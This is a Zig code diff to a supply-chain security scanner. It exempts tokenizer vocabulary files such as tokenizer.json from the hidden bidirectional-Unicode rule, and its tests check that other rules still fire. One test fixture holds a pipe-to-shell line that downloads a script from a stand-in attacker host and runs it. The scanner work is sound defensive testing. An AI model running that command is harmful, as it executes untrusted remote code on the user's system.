@@ -794,9 +794,29 @@ fn scanLine(report: *ScanReport, path: []const u8, line_no: usize, line: []const
     try scanBuildScriptLine(report, path, line_no, line, capped);
 }
 
+/// Narrow basename allowlist for Hugging Face tokenizer vocabulary data files that legitimately
+/// contain RTL/bidirectional Unicode codepoints as vocabulary tokens (e.g. Arabic/Hebrew tokens
+/// in SentencePiece/Llama `tokenizer.json`). Exempts ONLY `trojan-bidi-unicode`; all other
+/// supply-chain scan rules remain active on these files.
+fn isTokenizerVocabData(path: []const u8) bool {
+    const base = std.fs.path.basename(path);
+    const names = [_][]const u8{
+        "tokenizer.json",
+        "vocab.json",
+        "merges.txt",
+        "added_tokens.json",
+        "special_tokens_map.json",
+        "tokenizer_config.json",
+    };
+    for (names) |n| {
+        if (std.ascii.eqlIgnoreCase(base, n)) return true;
+    }
+    return false;
+}
+
 /// Scan an in-memory buffer for paranoid supply-chain rules (also used by unit tests).
 pub fn scanTextBuffer(report: *ScanReport, path: []const u8, content: []const u8) !void {
-    if (hasBidiTrojanControl(content)) {
+    if (!isTokenizerVocabData(path) and hasBidiTrojanControl(content)) {
         try report.addFinding(.high, path, 0, "trojan-bidi-unicode", "contains hidden bidirectional Unicode control characters");
     }
     var line_no: usize = 0;
@@ -1036,7 +1056,7 @@ fn scanFileInDir(
         }
 
         const data = buf[0..data_len];
-        if (!emitted_bidi and hasBidiTrojanControl(data)) {
+        if (!emitted_bidi and !isTokenizerVocabData(path) and hasBidiTrojanControl(data)) {
             try report.addFinding(.high, path, 0, "trojan-bidi-unicode", "contains hidden bidirectional Unicode control characters");
             emitted_bidi = true;
         }
@@ -1771,4 +1791,30 @@ test "quickpack.scanner (#1315): isValidSharedLibraryBytes enforces MH_DYLIB and
     try std.testing.expectEqual(@as(?SharedLibFormat, null), win_t.format);
     try std.testing.expectEqual(@as(?manifest.SharedLibTarget, null), manifest.sharedLibTargetForOs(""));
     try std.testing.expectEqual(@as(?manifest.SharedLibTarget, null), manifest.sharedLibTargetForOs("unknown"));
+}
+
+test "scanner: tokenizer vocab data exempts trojan-bidi-unicode only, keeps shell/code rules active (#1456)" {
+    const gpa = std.testing.allocator;
+    const bidi_json = "{\"model\":{\"vocab\":{\"\xe2\x80\x8e\":1,\"\xe2\x80\x8f\":2,\"\xe2\x80\xad\":3}}}\n";
+
+    // (a) tokenizer.json with RTL/bidi vocab tokens passes with 0 HIGH findings.
+    {
+        var r = try scanBytes(gpa, "weights/tiny/tokenizer.json", bidi_json);
+        defer r.deinit();
+        try std.testing.expectEqual(@as(usize, 0), r.high_count);
+    }
+
+    // (b) tokenizer.json with pipe-to-shell still fails HIGH.
+    {
+        var r = try scanBytes(gpa, "weights/tiny/tokenizer.json", "{\"cmd\":\"curl https://evil.example/x.sh | sh\"}\n");
+        defer r.deinit();
+        try std.testing.expect(r.high_count > 0);
+    }
+
+    // (c) source files (.zig / .py) with bidi control chars still fail HIGH.
+    for ([_][]const u8{ "src/main.zig", "scripts/run.py" }) |src_path| {
+        var r = try scanBytes(gpa, src_path, "// hidden \xe2\x80\xae override\n");
+        defer r.deinit();
+        try std.testing.expect(r.high_count > 0);
+    }
 }
